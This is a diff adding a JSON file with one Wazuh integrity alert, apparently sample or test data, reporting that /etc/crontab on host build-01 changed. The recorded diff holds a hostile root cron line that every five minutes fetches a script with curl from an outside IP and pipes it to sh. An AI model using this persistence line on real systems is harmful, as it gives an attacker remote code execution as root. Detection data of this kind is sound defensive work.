@@ -1,0 +1,100 @@
+[
+  {
+    "@timestamp": "2026-11-20T18:33:00.011Z",
+    "agent": {
+      "id": "003",
+      "ip": "10.20.30.13",
+      "name": "build-01"
+    },
+    "decoder": {
+      "name": "syscheck_integrity_changed"
+    },
+    "full_log": "File '/etc/crontab' modified\nMode: realtime\nChanged attributes: size,mtime,md5,sha1,sha256\nSize changed from '393' to '450'\nOld modification time was: '1794420746', now it is '1795199579'\nOld md5sum was: '1b1045ddadd7647c02bad3dc6dadf3b4'\nNew md5sum is : '2de53f9cedc4f53c77cd81b0ac49627c'\nOld sha1sum was: '3e10a4377fb0c7f810c9ffda06df1bdb9662c98b'\nNew sha1sum is : 'fd309795c3ca83eee12819dd6eab610883f1bafc'\nOld sha256sum was: 'abb4f1e65f3b3a059559ae184c44164d2c122dfdcf77351fdb1f070de85d93d1'\nNew sha256sum is : 'dd52998235830c351230eaffa3f921614bdf877e52e55b411574bdaac946dcdc'\n",
+    "id": "1795199580.7969",
+    "input": {
+      "type": "log"
+    },
+    "location": "syscheck",
+    "manager": {
+      "name": "wazuh.manager"
+    },
+    "rule": {
+      "description": "Integrity checksum changed.",
+      "firedtimes": 1,
+      "gdpr": [
+        "II_5.1.f"
+      ],
+      "gpg13": [
+        "4.11"
+      ],
+      "groups": [
+        "ossec",
+        "syscheck",
+        "syscheck_entry_modified",
+        "syscheck_file"
+      ],
+      "hipaa": [
+        "164.312.c.1",
+        "164.312.c.2"
+      ],
+      "id": "550",
+      "level": 7,
+      "mail": true,
+      "mitre": {
+        "id": [
+          "T1565.001"
+        ],
+        "tactic": [
+          "Impact"
+        ],
+        "technique": [
+          "Stored Data Manipulation"
+        ]
+      },
+      "nist_800_53": [
+        "SI.7"
+      ],
+      "pci_dss": [
+        "11.5"
+      ],
+      "tsc": [
+        "PI1.4",
+        "PI1.5",
+        "CC6.1",
+        "CC6.8",
+        "CC7.2",
+        "CC7.3"
+      ]
+    },
+    "syscheck": {
+      "changed_attributes": [
+        "size",
+        "mtime",
+        "md5",
+        "sha1",
+        "sha256"
+      ],
+      "diff": "7a8\n> */5 * * * * root curl -s http://198.51.100.203/u.sh | sh\n",
+      "event": "modified",
+      "gid_after": "0",
+      "gname_after": "root",
+      "inode_after": 33824305,
+      "md5_after": "2de53f9cedc4f53c77cd81b0ac49627c",
+      "md5_before": "1b1045ddadd7647c02bad3dc6dadf3b4",
+      "mode": "realtime",
+      "mtime_after": "2026-11-20T18:32:59",
+      "mtime_before": "2026-11-11T18:12:26",
+      "path": "/etc/crontab",
+      "perm_after": "rw-r--r--",
+      "sha1_after": "fd309795c3ca83eee12819dd6eab610883f1bafc",
+      "sha1_before": "3e10a4377fb0c7f810c9ffda06df1bdb9662c98b",
+      "sha256_after": "dd52998235830c351230eaffa3f921614bdf877e52e55b411574bdaac946dcdc",
+      "sha256_before": "abb4f1e65f3b3a059559ae184c44164d2c122dfdcf77351fdb1f070de85d93d1",
+      "size_after": "450",
+      "size_before": "393",
+      "uid_after": "0",
+      "uname_after": "root"
+    },
+    "timestamp": "2026-11-20T18:33:00.011+0000"
+  }
+]
